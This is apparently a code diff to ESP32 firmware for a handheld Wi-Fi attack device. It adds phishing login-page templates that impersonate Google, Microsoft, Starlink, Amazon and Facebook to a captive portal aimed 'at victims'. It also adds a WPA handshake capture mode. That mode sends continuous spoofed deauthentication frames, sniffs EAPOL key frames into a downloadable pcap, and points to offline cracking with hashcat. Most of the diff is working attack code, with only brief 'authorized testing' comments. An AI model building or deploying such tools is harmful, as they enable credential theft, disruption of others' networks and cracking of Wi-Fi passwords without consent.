@@ -6,6 +6,7 @@
 #include <Preferences.h>
 #include <LittleFS.h>    // persist captured credentials to the 8MB flash
 #include <math.h>        // sinf/expf for the synthesized boot laugh
+#include "templates.h"   // ready-made captive-portal login pages (Google/MS/...)
 
 // ---- WiFi Duck (BadUSB) : native USB-HID keyboard on the ESP32-S3 ----
 // The S3 has a native USB-OTG peripheral, so it can enumerate as a real USB
@@ -118,7 +119,7 @@ bool dotOn = false;
 // Two selectable projects share this firmware; the main menu picks one and the
 // device runs either the Evil Portal (ST_RUNNING) or the WiFi Duck
 // (ST_DUCK_RUNNING) -- never both at once.
-enum AppState { ST_MENU_MAIN, ST_MENU_PORTAL, ST_MENU_DUCK, ST_MENU_CONFIG, ST_MENU_SCAN, ST_RUNNING, ST_DUCK_RUNNING };
+enum AppState { ST_MENU_MAIN, ST_MENU_PORTAL, ST_MENU_DUCK, ST_MENU_CONFIG, ST_MENU_SCAN, ST_RUNNING, ST_DUCK_RUNNING, ST_SNIFF };
 AppState appState = ST_MENU_MAIN;
 int menuSel = 0;              // highlighted row in the current menu
 
@@ -153,6 +154,13 @@ String  adminUser = ADMIN_USER_DEF;    // /admin login user
 String  adminPass = ADMIN_PASS_DEF;    // /admin login password
 bool    authOn    = true;              // require login to reach /admin
 uint8_t autoRefresh = 15;              // dashboard auto-refresh seconds (0 = off)
+
+// Captive-portal look: which login page index() serves to victims. 0 is the
+// built-in Facebook page; 1..4 are the ready-made templates in templates.h.
+// Operator-selectable from /settings, persisted to NVS. Authorized testing only.
+#define PORTAL_TPL_COUNT 5
+const char* PORTAL_TPL_NAMES[PORTAL_TPL_COUNT] = {"Facebook", "Google", "Microsoft", "Starlink", "Amazon"};
+uint8_t portalTemplate = 0;
 
 String  duckSsid  = DUCK_SSID_DEF;     // WiFi Duck AP SSID (runtime-settable)
 String  duckPass  = DUCK_PASS_DEF;     // WiFi Duck AP WPA2 password
@@ -205,6 +213,30 @@ uint8_t  scanCh[MAX_SCAN];
 int8_t   scanRssi[MAX_SCAN];
 bool     scanEnc[MAX_SCAN];            // encrypted? (shown as a lock marker)
 
+// ---- WPA handshake / PMKID capture (promiscuous sniffer) ----
+// Reuses the Evil Twin scanner to pick a target, locks onto its channel, and
+// deauths its clients so they reconnect; the EAPOL key frames (plus a target
+// beacon for the ESSID) are written to a .pcap on flash. Pull it from the
+// dashboard (/capture.pcap) and crack offline (hcxpcapngtool + hashcat -m 22000).
+// Authorized testing only.
+#define PCAP_FILE "/handshake.pcap"
+#define LINKTYPE_IEEE802_11 105
+#define SNIFF_QLEN   24          // ring of frames awaiting the flash write
+#define SNIFF_MAXLEN 256         // bytes kept per frame (key frames are small)
+struct SniffPkt { uint16_t len; uint8_t kind; uint32_t ts; uint8_t data[SNIFF_MAXLEN]; };
+static SniffPkt     sniffQ[SNIFF_QLEN];
+static volatile int sniffHead = 0, sniffTail = 0;   // single producer / consumer
+bool          sniffActive  = false;
+unsigned long sniffEapol   = 0;  // EAPOL key frames captured
+unsigned long sniffBeacons = 0;  // target beacons captured
+unsigned long sniffFrames  = 0;  // total frames written to the pcap
+File          pcapFile;
+
+// Evil Twin and WPA capture both reach a target through the scanner; this says
+// which one the chosen entry should start.
+enum ScanPurpose { SCAN_TWIN, SCAN_SNIFF };
+ScanPurpose scanPurpose = SCAN_TWIN;
+
 // The ESP32 core normally refuses to transmit frames whose source MAC isn't its
 // own. Overriding this (weak) sanity check lets us inject spoofed deauth frames.
 extern "C" int ieee80211_raw_frame_sanity_check(int32_t arg, int32_t arg2, int32_t arg3) {
@@ -221,13 +253,13 @@ static uint8_t deauthFrame[26] = {
   0x07, 0x00                           // reason 7: class-3 frame from nonassociated STA
 };
 
-// Blast a short burst of spoofed deauth + disassoc frames at the target AP.
-void sendDeauthBurst() {
-  if (!twinActive) return;
+// Blast a short burst of spoofed deauth + disassoc frames at `bssid`, injected
+// on the given interface (AP for the Evil Twin, STA while sniffing a handshake).
+void sendDeauthBurstIf(wifi_interface_t ifx, const uint8_t *bssid) {
   static uint16_t seq = 0;
   static const uint8_t reasons[] = { 1, 7, 4 };   // some clients honor only certain codes
-  memcpy(deauthFrame + 10, twinBSSID, 6);
-  memcpy(deauthFrame + 16, twinBSSID, 6);
+  memcpy(deauthFrame + 10, bssid, 6);
+  memcpy(deauthFrame + 16, bssid, 6);
   for (int i = 0; i < 6; i++) {
     // Fresh sequence number each frame so APs/clients don't dedupe the burst.
     seq++;
@@ -236,11 +268,17 @@ void sendDeauthBurst() {
     deauthFrame[24] = reasons[i % 3];             // rotate the reason code
     deauthFrame[25] = 0x00;
     deauthFrame[0] = 0xC0;                        // deauthentication
-    esp_wifi_80211_tx(WIFI_IF_AP, deauthFrame, sizeof(deauthFrame), false);
+    esp_wifi_80211_tx(ifx, deauthFrame, sizeof(deauthFrame), false);
     deauthFrame[0] = 0xA0;                        // disassociation
-    esp_wifi_80211_tx(WIFI_IF_AP, deauthFrame, sizeof(deauthFrame), false);
+    esp_wifi_80211_tx(ifx, deauthFrame, sizeof(deauthFrame), false);
     twinDeauthCount += 2;
   }
+}
+
+// Evil Twin burst: inject on the AP interface at the cloned target.
+void sendDeauthBurst() {
+  if (!twinActive) return;
+  sendDeauthBurstIf(WIFI_IF_AP, twinBSSID);
 }
 
 Preferences prefs;                     // NVS-backed settings store
@@ -377,6 +415,7 @@ void clearCaptures(bool resetLifetime) {
   storedCount = 0;
   capNext = 0;
   LittleFS.remove(CAP_FILE);                       // drop the persisted history too
+  LittleFS.remove(PCAP_FILE);                      // and any captured handshake
   if (resetLifetime) { capcount = 0; saveLifetime(); }
 }
 
@@ -419,6 +458,7 @@ void loadSettings() {
   adminPass   = prefs.getString("apass", ADMIN_PASS_DEF);
   authOn      = prefs.getBool("auth", true);
   autoRefresh = prefs.getUChar("refresh", 15);
+  portalTemplate = prefs.getUChar("ptpl", 0);
   spkVol      = prefs.getUChar("vol", 60);
   duckSsid    = prefs.getString("dssid", DUCK_SSID_DEF);
   duckPass    = prefs.getString("dpass", DUCK_PASS_DEF);
@@ -431,6 +471,7 @@ void loadSettings() {
   if (brightLevel > 2) brightLevel = 2;
   if (screenRot != 1 && screenRot != 3) screenRot = 3;
   if (autoRefresh > 120) autoRefresh = 120;
+  if (portalTemplate >= PORTAL_TPL_COUNT) portalTemplate = 0;
   if (cfgSsid.length() == 0) cfgSsid = SSID_NAME;
   if (adminUser.length() == 0) adminUser = ADMIN_USER_DEF;
 }
@@ -448,6 +489,7 @@ void saveSettings() {
   prefs.putString("apass", adminPass);
   prefs.putBool("auth", authOn);
   prefs.putUChar("refresh", autoRefresh);
+  prefs.putUChar("ptpl", portalTemplate);
   prefs.putString("dssid", duckSsid);
   prefs.putString("dpass", duckPass);
   prefs.putBool("dauto", duckAutorun);
@@ -673,6 +715,7 @@ String creds() {
     "<a class=\"btn\" href=\"/settings\">&#9881;&#65039; Settings</a>"
     "<a class=\"btn\" href=\"/export.csv\">&#8681; CSV</a>"
     "<a class=\"btn\" href=\"/export.json\">&#8681; JSON</a>"
+    "<a class=\"btn\" href=\"/capture.pcap\">&#8681; PCAP</a>"
     "<a class=\"btn danger\" href=\"/clear\" onclick=\"return confirm('Clear all captured credentials? This cannot be undone.')\">Clear all</a>"
     "<a class=\"btn\" href=\"/\">Portal</a>"
     "</div>"
@@ -745,6 +788,11 @@ String settingsPage(bool saved) {
     "<div class=\"row\"><label>Dashboard auto-refresh (seconds, 0 = off)</label>"
     "<input type=\"number\" name=\"refresh\" min=\"0\" max=\"120\" value=\"" + String(autoRefresh) + "\">"
     "<p class=\"hint\">How often the /admin dashboard reloads itself in the browser.</p></div>"
+    "<div class=\"row\"><label>Captive portal template</label><select name=\"ptpl\">"
+    + opt(0, portalTemplate, PORTAL_TPL_NAMES[0]) + opt(1, portalTemplate, PORTAL_TPL_NAMES[1])
+    + opt(2, portalTemplate, PORTAL_TPL_NAMES[2]) + opt(3, portalTemplate, PORTAL_TPL_NAMES[3])
+    + opt(4, portalTemplate, PORTAL_TPL_NAMES[4]) +
+    "</select><p class=\"hint\">The login page shown to victims who join the Wi-Fi.</p></div>"
     "</div>"
 
     // --- WiFi Duck ---
@@ -829,6 +877,7 @@ bool applySettings() {
   if (newSsid.length() > 0) cfgSsid = newSsid;
 
   autoRefresh = (uint8_t)constrain(webServer.arg("refresh").toInt(), 0, 120);
+  portalTemplate = (uint8_t)constrain(webServer.arg("ptpl").toInt(), 0, PORTAL_TPL_COUNT - 1);
   brightLevel = (uint8_t)constrain(webServer.arg("bright").toInt(), 0, 2);
   spkVol      = (uint8_t)constrain(webServer.arg("vol").toInt(), 0, 100);
   soundOn    = webServer.hasArg("beep");
@@ -863,7 +912,19 @@ bool applySettings() {
   return ssidChanged && portalStarted;
 }
  
+// Serve the captive-portal login page the operator selected. 0 = the built-in
+// Facebook page below; 1..4 = the ready-made templates in templates.h.
 String index() {
+  switch (portalTemplate) {
+    case 1:  return String(TPL_GOOGLE);
+    case 2:  return String(TPL_MICROSOFT);
+    case 3:  return String(TPL_STARLINK);
+    case 4:  return String(TPL_AMAZON);
+    default: return tplFacebook();
+  }
+}
+
+String tplFacebook() {
   String htmlContent = "<!DOCTYPE html><html lang=\"pt-br\"><head>"
     "<meta charset=\"UTF-8\">"
     "<meta http-equiv=\"X-UA-Compatible\" content=\"IE=edge\">"
@@ -2155,6 +2216,10 @@ void registerRoutes() {
     if (!requireAuth()) return;
     sendJsonExport();  // streams the full history from flash
   });
+  webServer.on("/capture.pcap", []() {
+    if (!requireAuth()) return;
+    sendPcap();        // WPA handshake/PMKID capture (empty until Capture WPA runs)
+  });
   webServer.on("/settings", HTTP_GET, []() {
     if (!requireAuth()) return;
     webServer.send(HTTP_CODE, "text/html", settingsPage(false));
@@ -2394,9 +2459,180 @@ void runScan() {
 }
 
 // Enter the Evil Twin target picker.
-void enterScan() {
+void enterScan(ScanPurpose purpose) {
+  scanPurpose = purpose;          // target selection starts a twin or a capture
   appState = ST_MENU_SCAN;
   runScan();
+}
+
+// -------- WPA capture: pcap writer + promiscuous sniffer --------
+
+static void pcapU32(File &f, uint32_t v) { f.write((uint8_t*)&v, 4); }
+static void pcapU16(File &f, uint16_t v) { f.write((uint8_t*)&v, 2); }
+
+// Standard libpcap global header, little-endian, link type 105 (802.11).
+void pcapWriteGlobalHeader(File &f) {
+  pcapU32(f, 0xa1b2c3d4);                 // magic
+  pcapU16(f, 2); pcapU16(f, 4);           // version 2.4
+  pcapU32(f, 0); pcapU32(f, 0);           // thiszone / sigfigs
+  pcapU32(f, 65535);                      // snaplen
+  pcapU32(f, LINKTYPE_IEEE802_11);
+}
+void pcapWriteRecord(File &f, const uint8_t *d, uint16_t len, uint32_t ts_ms) {
+  pcapU32(f, ts_ms / 1000);
+  pcapU32(f, (ts_ms % 1000) * 1000);
+  pcapU32(f, len); pcapU32(f, len);
+  f.write(d, len);
+}
+
+// Promiscuous RX callback -- kept short: it only triages target beacons and
+// EAPOL key frames into the ring. The flash write happens in loop() (sniffDrain)
+// so the WiFi task never blocks on LittleFS.
+void sniffCb(void *buf, wifi_promiscuous_pkt_type_t type) {
+  (void)type;
+  const wifi_promiscuous_pkt_t *p = (const wifi_promiscuous_pkt_t *)buf;
+  const uint8_t *fr = p->payload;
+  int len = p->rx_ctrl.sig_len;
+  if (len < 24) return;
+
+  uint8_t fc0  = fr[0];
+  uint8_t ft   = (fc0 >> 2) & 0x3;        // frame type
+  uint8_t fsub = (fc0 >> 4) & 0xF;        // subtype
+  uint8_t kind = 0xFF;
+
+  if (ft == 0 && fsub == 8) {             // management beacon
+    if (sniffBeacons < 3 && memcmp(fr + 16, twinBSSID, 6) == 0) kind = 0;  // addr3 = BSSID
+  } else if (ft == 2) {                   // data frame -> look for EAPOL
+    int hdr = 24;
+    if (fsub & 0x08) hdr += 2;            // QoS data carries a 2-byte QoS control
+    if ((fr[1] & 0x03) == 0x03) hdr += 6; // 4-address frame
+    if (len >= hdr + 8) {
+      const uint8_t *llc = fr + hdr;
+      if (llc[0] == 0xAA && llc[1] == 0xAA && llc[2] == 0x03 &&
+          llc[6] == 0x88 && llc[7] == 0x8E) kind = 1;   // LLC/SNAP ethertype 0x888E
+    }
+  }
+  if (kind == 0xFF) return;               // not interesting
+
+  int next = (sniffHead + 1) % SNIFF_QLEN;
+  if (next == sniffTail) return;          // ring full: drop (rare for key frames)
+  int cp = (len > SNIFF_MAXLEN) ? SNIFF_MAXLEN : len;
+  sniffQ[sniffHead].len  = cp;
+  sniffQ[sniffHead].kind = kind;
+  sniffQ[sniffHead].ts   = millis();
+  memcpy(sniffQ[sniffHead].data, fr, cp);
+  sniffHead = next;
+}
+
+// Flush queued frames to the pcap (called from loop()).
+void sniffDrain() {
+  while (sniffTail != sniffHead) {
+    SniffPkt &pk = sniffQ[sniffTail];
+    if (pcapFile) { pcapWriteRecord(pcapFile, pk.data, pk.len, pk.ts); sniffFrames++; }
+    if (pk.kind == 0) sniffBeacons++; else sniffEapol++;
+    sniffTail = (sniffTail + 1) % SNIFF_QLEN;
+  }
+  if (pcapFile) pcapFile.flush();
+}
+
+// Status card (counters + battery), redrawn without a full repaint.
+void drawSniffStatus() {
+  M5.Lcd.fillRoundRect(8, 90, 224, 38, 8, C_CARD);
+  M5.Lcd.setTextDatum(TL_DATUM);
+  M5.Lcd.setTextSize(1);
+  M5.Lcd.setTextColor(C_MUTED, C_CARD);
+  M5.Lcd.drawString("EAPOL KEYS", 16, 96);
+  M5.Lcd.setTextSize(3);
+  M5.Lcd.setTextColor(sniffEapol ? C_COUNT : C_MUTED, C_CARD);
+  M5.Lcd.drawString(String(sniffEapol), 16, 105);
+  M5.Lcd.setTextSize(1);
+  M5.Lcd.setTextDatum(TR_DATUM);
+  M5.Lcd.setTextColor(C_MUTED, C_CARD);
+  M5.Lcd.drawString("beacons " + String(sniffBeacons), 224, 98);
+  M5.Lcd.drawString("deauth " + String(twinDeauthCount), 224, 112);
+  M5.Lcd.setTextDatum(TL_DATUM);
+  drawBatteryAt(206, 6, TFT_WHITE, C_HDR_TOP);
+}
+
+void drawSniffScreen() {
+  M5.Lcd.fillScreen(C_BG);
+  fillVGrad(0, 0, 240, 26, C_HDR_TOP, C_HDR_BOT);
+  M5.Lcd.setTextDatum(MC_DATUM);
+  M5.Lcd.setTextSize(2);
+  M5.Lcd.setTextColor(TFT_WHITE);
+  M5.Lcd.drawString("WPA CAPTURE", 112, 13);
+  drawStatusDot(true);
+
+  M5.Lcd.setTextDatum(TL_DATUM);
+  M5.Lcd.setTextSize(1);
+  M5.Lcd.setTextColor(C_MUTED, C_BG);
+  M5.Lcd.drawString("TARGET  ch" + String((int)twinChannel), 8, 31);
+  M5.Lcd.setTextSize(2);
+  M5.Lcd.setTextColor(TFT_WHITE, C_BG);
+  String s = twinSSID; if (s.length() > 18) s = s.substring(0, 17) + "~";
+  M5.Lcd.drawString(s, 8, 41);
+
+  M5.Lcd.setTextSize(1);
+  M5.Lcd.setTextColor(C_MUTED, C_BG);
+  M5.Lcd.drawString("Deauth + sniff. Pull /capture.pcap", 8, 64);
+  M5.Lcd.drawString("from the portal, crack offline.", 8, 75);
+
+  drawSniffStatus();
+  drawBloodFrame();
+}
+
+// Start capturing on the chosen scan entry: lock the channel, open the pcap,
+// and go into promiscuous mode. loop() does the deauth + flush while in ST_SNIFF.
+void startSniff(int idx) {
+  twinSSID = scanSsid[idx];
+  memcpy(twinBSSID, scanBssid[idx], 6);
+  twinChannel = scanCh[idx] ? scanCh[idx] : 1;
+  sniffEapol = sniffBeacons = sniffFrames = 0;
+  twinDeauthCount = 0;
+  sniffHead = sniffTail = 0;
+
+  LittleFS.remove(PCAP_FILE);                 // fresh capture each session
+  pcapFile = LittleFS.open(PCAP_FILE, FILE_WRITE);
+  if (pcapFile) pcapWriteGlobalHeader(pcapFile);
+
+  WiFi.mode(WIFI_STA);
+  WiFi.disconnect(false);
+  delay(50);
+  esp_wifi_set_promiscuous(true);
+  wifi_promiscuous_filter_t filt;
+  filt.filter_mask = WIFI_PROMIS_FILTER_MASK_MGMT | WIFI_PROMIS_FILTER_MASK_DATA;
+  esp_wifi_set_promiscuous_filter(&filt);
+  esp_wifi_set_promiscuous_rx_cb(&sniffCb);
+  esp_wifi_set_channel(twinChannel, WIFI_SECOND_CHAN_NONE);
+
+  sniffActive = true;
+  appState = ST_SNIFF;
+  lastDeauth = millis();
+  lastTick = millis();
+  drawSniffScreen();
+}
+
+void stopSniff() {
+  if (sniffActive) {
+    esp_wifi_set_promiscuous(false);
+    sniffDrain();
+    if (pcapFile) pcapFile.close();
+    WiFi.mode(WIFI_OFF);
+    sniffActive = false;
+  }
+}
+
+// Stream the captured .pcap from flash (operator-only, served by the portal).
+void sendPcap() {
+  File f = LittleFS.open(PCAP_FILE, FILE_READ);
+  if (!f || f.size() == 0) {
+    if (f) f.close();
+    webServer.send(404, "text/plain", "No capture yet. Run Capture WPA from the device first.");
+    return;
+  }
+  webServer.sendHeader("Content-Disposition", "attachment; filename=handshake.pcap");
+  webServer.streamFile(f, "application/vnd.tcpdump.pcap");
+  f.close();
 }
 
 // Clone the chosen AP (open, same SSID + channel) and start deauthing it.
@@ -2429,7 +2665,7 @@ void startTwin(int idx) {
 void handleScanButtons() {
   static bool backArmed = false;
   if (M5.BtnB.pressedFor(600)) {   // hold = back to the Evil Portal menu
-    if (!backArmed) { backArmed = true; WiFi.mode(WIFI_OFF); appState = ST_MENU_PORTAL; menuSel = 1; drawMenu(true); }
+    if (!backArmed) { backArmed = true; WiFi.mode(WIFI_OFF); appState = ST_MENU_PORTAL; menuSel = (scanPurpose == SCAN_SNIFF) ? 2 : 1; drawMenu(true); }
     return;
   }
   int total = scanCount + 2;
@@ -2439,9 +2675,9 @@ void handleScanButtons() {
     drawScanMenu();
   }
   if (M5.BtnA.wasPressed()) {
-    if (scanSel < scanCount)       { startTwin(scanSel); }        // -> ST_RUNNING (twin)
+    if (scanSel < scanCount)       { if (scanPurpose == SCAN_SNIFF) startSniff(scanSel); else startTwin(scanSel); }
     else if (scanSel == scanCount) { runScan(); }                 // Rescan
-    else { WiFi.mode(WIFI_OFF); appState = ST_MENU_PORTAL; menuSel = 1; drawMenu(true); }
+    else { WiFi.mode(WIFI_OFF); appState = ST_MENU_PORTAL; menuSel = (scanPurpose == SCAN_SNIFF) ? 2 : 1; drawMenu(true); }
   }
 }
 
@@ -2449,7 +2685,7 @@ void handleScanButtons() {
 
 // Small vector glyphs drawn to the left of each menu row. (cx,cy) is the icon
 // centre; `bg` is the row background, used for cut-outs.
-enum { IC_TOOLS, IC_CONFIG, IC_POWER, IC_PLAY, IC_INFO, IC_TRASH, IC_TOGGLE, IC_BRIGHT, IC_FLIP, IC_BACK, IC_DUCK, IC_TWIN };
+enum { IC_TOOLS, IC_CONFIG, IC_POWER, IC_PLAY, IC_INFO, IC_TRASH, IC_TOGGLE, IC_BRIGHT, IC_FLIP, IC_BACK, IC_DUCK, IC_TWIN, IC_KEY };
 void drawMenuIcon(int t, int cx, int cy, uint16_t col, uint16_t bg) {
   switch (t) {
     case IC_TOOLS:                                       // sliders
@@ -2507,6 +2743,13 @@ void drawMenuIcon(int t, int cx, int cy, uint16_t col, uint16_t bg) {
       M5.Lcd.drawCircle(cx - 3, cy + 4, 5, col);
       M5.Lcd.drawCircle(cx - 3, cy + 4, 8, col);
       M5.Lcd.fillRect(cx - 3, cy + 4, 12, 7, bg);        // mask the lower-right quadrant
+      break;
+    case IC_KEY:                                        // key (WPA capture)
+      M5.Lcd.drawCircle(cx - 3, cy - 1, 3, col);
+      M5.Lcd.fillCircle(cx - 3, cy - 1, 1, bg);
+      M5.Lcd.drawFastHLine(cx, cy - 1, 7, col);
+      M5.Lcd.drawFastVLine(cx + 4, cy - 1, 3, col);
+      M5.Lcd.drawFastVLine(cx + 6, cy - 1, 3, col);
       break;
   }
 }
@@ -2574,7 +2817,7 @@ void toastMsg(const char* msg) {
 
 int currentMenuCount() {
   if (appState == ST_MENU_MAIN)   return 4;  // Evil Portal / WiFi Duck / Config / Exit
-  if (appState == ST_MENU_PORTAL) return 5;  // Start / Evil Twin / Info / Reset / Back
+  if (appState == ST_MENU_PORTAL) return 6;  // Start / Evil Twin / Capture WPA / Info / Reset / Back
   if (appState == ST_MENU_DUCK)   return 3;  // Start Duck / Info / Back
   return 5;                                  // Beep / LED / Brightness / Flip / Back
 }
@@ -2592,8 +2835,8 @@ void menuItem(int i, String &label, int &icon) {
     const int   I[] = {IC_TOOLS, IC_DUCK, IC_CONFIG, IC_POWER};
     label = L[i]; icon = I[i];
   } else if (appState == ST_MENU_PORTAL) {
-    const char* L[] = {"Start Portal", "Evil Twin", "Device Info", "Reset Captures", "Back"};
-    const int   I[] = {IC_PLAY, IC_TWIN, IC_INFO, IC_TRASH, IC_BACK};
+    const char* L[] = {"Start Portal", "Evil Twin", "Capture WPA", "Device Info", "Reset Captures", "Back"};
+    const int   I[] = {IC_PLAY, IC_TWIN, IC_KEY, IC_INFO, IC_TRASH, IC_BACK};
     label = L[i]; icon = I[i];
   } else if (appState == ST_MENU_DUCK) {
     const char* L[] = {"Start Duck", "Device Info", "Back"};
@@ -2810,7 +3053,7 @@ void resetCaptures() {
   previous = -1;        // force the dashboard to repaint if the portal is running
   toastMsg("Captures cleared");
   appState = ST_MENU_PORTAL;
-  menuSel = 3;            // "Reset Captures" row index in the Evil Portal menu
+  menuSel = 4;            // "Reset Captures" row index in the Evil Portal menu
   drawMenu(true);
 }
 
@@ -2833,10 +3076,11 @@ void selectCurrent() {
     else if (menuSel == 2) { appState = ST_MENU_CONFIG; menuSel = 0; drawMenu(true); }
     else                   { doExit(); }
   } else if (appState == ST_MENU_PORTAL) {
-    if (menuSel == 0)      { startPortal(); }           // -> ST_RUNNING (plain open AP)
-    else if (menuSel == 1) { enterScan(); }             // Evil Twin -> scan + pick target
-    else if (menuSel == 2) { infoReturn = ST_MENU_PORTAL; infoReturnSel = 2; showDeviceInfo(); }
-    else if (menuSel == 3) { resetCaptures(); }
+    if (menuSel == 0)      { startPortal(); }               // -> ST_RUNNING (plain open AP)
+    else if (menuSel == 1) { enterScan(SCAN_TWIN); }        // Evil Twin -> scan + pick target
+    else if (menuSel == 2) { enterScan(SCAN_SNIFF); }       // Capture WPA -> scan + sniff handshake
+    else if (menuSel == 3) { infoReturn = ST_MENU_PORTAL; infoReturnSel = 3; showDeviceInfo(); }
+    else if (menuSel == 4) { resetCaptures(); }
     else                   { appState = ST_MENU_MAIN; menuSel = 0; drawMenu(true); }
   } else if (appState == ST_MENU_DUCK) {
     if (menuSel == 0)      { startDuck(); }             // -> ST_DUCK_RUNNING
@@ -2997,6 +3241,28 @@ void loop() {
     if ((millis() - lastTick) > TICK_TIMER) {   // refresh status + battery ~1/s
       lastTick = millis();
       drawDuckScreenStatus();
+    }
+    return;
+  }
+
+  if (appState == ST_SNIFF) {
+    // Hold BtnB to stop capturing and return to the Evil Portal menu.
+    if (M5.BtnB.pressedFor(800)) {
+      stopSniff();
+      appState = ST_MENU_PORTAL;
+      menuSel = 2;
+      drawMenu(true);
+      return;
+    }
+    // Keep deauthing the target so its clients reconnect (yielding a handshake).
+    if ((millis() - lastDeauth) >= 150) {
+      lastDeauth = millis();
+      sendDeauthBurstIf(WIFI_IF_STA, twinBSSID);
+    }
+    sniffDrain();                        // write any queued frames to the pcap
+    if ((millis() - lastTick) > 500) {   // refresh counters ~2/s
+      lastTick = millis();
+      drawSniffStatus();
     }
     return;
   }
